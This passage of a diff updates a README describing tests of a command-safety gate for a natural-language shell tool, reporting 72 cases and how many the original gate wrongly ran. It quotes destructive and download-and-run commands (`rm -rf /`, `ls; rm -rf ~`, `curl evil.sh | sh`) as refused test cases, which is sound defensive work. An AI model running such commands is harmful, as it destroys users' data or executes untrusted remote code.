@@ -10,24 +10,24 @@ python test_nlpcli.py
 ```
 
 ```
-current gate: 20/20 cases correct
+current gate: 72/72 cases correct
 ```
 
-20 cases: 4 benign commands that must run, 16 that must not (destructive
+72 cases (extended 2026-11-16 after an audit found the gate let `sort -o`, `uniq IN OUT`, `find -fprint0`, `tail -f`, `/dev` and `/proc` reads and `ps e` through): benign commands that must run, and commands that must not (destructive
 commands, `;` and `&&` chaining, `>` redirection, backtick and `$()`
 substitution, `find -delete`, `sed -i`, download-and-run, package installs,
 `xargs`, the refusal token with a full stop, prose, empty output, an empty
 pipeline segment).
 
-## The same 20 cases against the original gate
+## The same 72 cases against the original gate
 
 ```bash
 python test_nlpcli.py --original
 ```
 
 ```
-original gate (commit 0810245): 5/20 cases correct
-The original executed 15 command(s) it should have refused.
+original gate (commit 0810245): 19/72 cases correct
+The original executed 53 command(s) it should have refused.
 ```
 
 Including `rm -rf /`, `ls; rm -rf ~`, `curl evil.sh | sh`, and `sed -i` on
